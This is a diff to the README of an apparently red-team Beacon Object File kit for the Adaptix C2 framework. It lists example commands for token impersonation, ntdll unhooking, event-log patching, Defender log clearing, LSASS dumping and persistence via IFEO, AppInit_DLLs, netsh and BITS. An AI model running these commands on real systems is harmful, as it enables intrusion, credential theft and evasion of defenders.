+| `bof-tokenimpersonate` | `bof-tokenimpersonate 1234 "cmd.exe /c whoami" 0` | Impersonate a process token and optionally start a child (`primary=1`) |
+| `bof-namedpipeimpersonate` | `bof-namedpipeimpersonate mypipe 30000` | Wait for a pipe client, impersonate it and report its identity |
+| `bof-pplkill` | `bof-pplkill 1234` | Report protection and terminate when allowed; PPL targets are refused, no BYOVD |
+| `bof-patchntdll` | `bof-patchntdll NtCreateFile,NtOpenProcess` | Restore hooked syscall stubs from the on-disk ntdll |
+| `bof-evtxpatch` | `bof-evtxpatch 0 0x12345 I_UNDERSTAND` | Detection by default; guided single-byte `ret` patch in `wevtsvc.dll` |
+| `bof-stomp-pe` | `bof-stomp-pe payload.dll` | Zero a loaded module's DOS/PE header to defeat header-walking scanners |
 
 ### Registry / persistence
 
@@ -326,11 +409,15 @@ Extension-Kit.
 | `bof-addlocalcert` | `bof-addlocalcert machine CN=AdaptixBOFKit` | Create self-signed cert in `MY` |
 | `bof-addfirewallrule` | `bof-addfirewallrule add AdaptixC2 443 tcp allow` | Add/remove/list firewall rules |
 | `bof-lnkgenerator` | `bof-lnkgenerator C:\Users\Public\Update.lnk C:\Windows\System32\cmd.exe /c calc.exe` | Create a `.lnk` shortcut |
+| `bof-startup-lnk` | `bof-startup-lnk C:\Users\Public\p.exe "" Updater.lnk user` | Write a startup-folder shortcut for logon persistence |
 | `bof-startwebclient` | `bof-startwebclient` | Start the WebClient (WebDAV) service |
 | `bof-wmisubscription` | `bof-wmisubscription Updater "cmd.exe /c calc.exe"` | Permanent WMI filter/consumer/binding (remove supported) |
 | `bof-ifeo` | `bof-ifeo sethc.exe "C:\Windows\System32\cmd.exe"` | Image File Execution Options debugger hijack (`remove`) |
 | `bof-ghost-task` | `bof-ghost-task Updater C:\Windows\System32\cmd.exe /c calc.exe` | Register a task, then deny Users read/execute |
 | `bof-printmonitor` | `bof-printmonitor AcmeMon C:\Windows\Temp\acmemon.dll` | Register a Spooler monitor DLL and restart Spooler |
+| `bof-bitsjob` | `bof-bitsjob "C:\Windows\Temp\p.exe" "Windows Update" 0` | BITS job with `SetNotifyCmdLine`; `remove=1` cancels matching jobs |
+| `bof-netshpersistence` | `bof-netshpersistence C:\Windows\Temp\h.dll bof 0` | Helper DLL under `HKLM\SOFTWARE\Microsoft\NetSh` |
+| `bof-appinit` | `bof-appinit C:\Windows\Temp\h.dll 0` | `AppInit_DLLs` plus `LoadAppInit_DLLs=1`, `RequireSignedAppInit_DLLs=0` |
 
 ### Post-exploitation / utility
 
@@ -349,6 +436,9 @@ Extension-Kit.
 | `bof-selfdelete` | `bof-selfdelete reboot` | Reboot/helper-based removal of the agent image |
 | `bof-prefetchdel` | `bof-prefetchdel mimikatz.exe` | Delete matching Prefetch entries |
 | `bof-clearmplog` | `bof-clearmplog all` | Clear Defender Operational/WHC event logs |
+| `bof-pebwalk` | `bof-pebwalk 1234 all 0` | PEB image, command line, environment names and module list (values with `reveal=1`) |
+| `bof-pipeexec` | `bof-pipeexec mypipe "cmd.exe /c whoami" 60000` | Impersonate a pipe client and run a command with its token |
+| `bof-syscallstub` | `bof-syscallstub "" 1` | Resolve SSNs from clean ntdll and emit or install direct syscall stubs |
 
 ---
 
@@ -357,25 +447,34 @@ Extension-Kit.
 [`COVERAGE.md`](COVERAGE.md) contains a row-by-row coverage map for all **285**
 rows. The short version:
 
-- **Native (160 rows):** recon, networking, account/AD enumeration, LDAP,
+- **Native (163 rows):** recon, networking, account/AD enumeration, LDAP,
   registry, services, scheduled tasks, VSS, ADCS, WFP, handle introspection,
   credential-manager, DPAPI secret, certificate, clipboard,
   Kerberos ticket/key, injection, hashing, Defender, event log and file
   utilities, COM/trust-provider persistence, firewall rules and shortcuts,
   token manipulation, lateral execution, process injection, timestomping,
   ACL editing, gMSA/RBCD/shadow-credential writes, WMI subscriptions, IFEO,
-  print monitors, WOW64 patching, handle stripping and process ACLs.
-- **Partially native (41 rows):** `Kerberoast`, `DllEnvHijacking`, `EnumWSC`,
+  print monitors, WOW64 patching, handle stripping, process ACLs, TGT
+  delegation, Chrome v20 app-bound decryption, service-path auditing,
+  token/pipe impersonation, BITS/netsh/AppInit persistence and syscall stubs.
+- **Partially native (39 rows):** `Kerberoast`, `DllEnvHijacking`, `EnumWSC`,
   `EnumSecProducts`, `SafeHarbor`, `SilenceSysmon`, `GeoLocation_BOF`,
   `ExecuteCrossSession`, `TrustMeBOF`, WinRM, GPO secret decryption
   fallbacks, browser credential/history readers, keylogging, LDAP/OSEP
   suites, DCSync rights, LSA secrets, DPAPI masterkeys, UAC/SpoolSS
   coercion, jump-list targets and handle stripping.
-- **Upstream (84 rows):** LSASS dumping suites (nanodump, PPLDump, WerDump,
+- **Upstream (83 rows):** LSASS dumping suites (nanodump, PPLDump, WerDump,
   GhostKatz), Kerberos/Rubeus ports, DCSync replication, ADCS
   request/exploit chains, CLR hosting, PoolParty and other injection
   families, SQL-BOF, BYOVD, clipboard-history thieves and similar multi-file
   projects.
+
+The 246 objects / 278 commands include 71 additional native BOFs that do not
+map to a `bofs.md` row (patch inventory, pipe DACLs, environment/token hunting,
+ICMP/RPC/DFS/port sweeps, pass-the-ticket, credential prompts, PPL reporting,
+ntdll patching, named-pipe execution, heap/address-space inspection, kernel and
+ETW surface mapping, AD ACL/GPO audits and forensic artifact parsing); see the
+appendix in `COVERAGE.md`.
 
 For the upstream rows use the **official Adaptix Extension-Kit**, which already
 packages and maintains them for Adaptix:
@@ -485,7 +584,9 @@ cmd_hello.setPreHook(function (id, cmdline, parsed_json, ...parsed_lines) {
 - `bof-vssenum` and `bof-wfpenum` usually need admin; `bof-schtaskscreate`/`delete` need
   write access to the target task folder. `bof-addlocalcert machine` needs admin.
 - `bof-evtxsearch` renders up to 200 events per call; large XPath queries can be
-  slow inside the agent. `bof-wfpenum` limits output to 400 filters.
+  slow inside the agent. Pass the trailing `skip` value to page through newer
+  results. `bof-wfpenum` prints 400 filters/sublayers per section by default;
+  its trailing `skip` and `max` arguments page or widen the listing.
 - `bof-procdump` on LSASS needs an elevated/SYSTEM context and produces a large
   file; `MiniDumpWithFullMemory` is intentionally used.
 - `bof-regsave` and `bof-dpapissystem` require administrator/SYSTEM; failures are
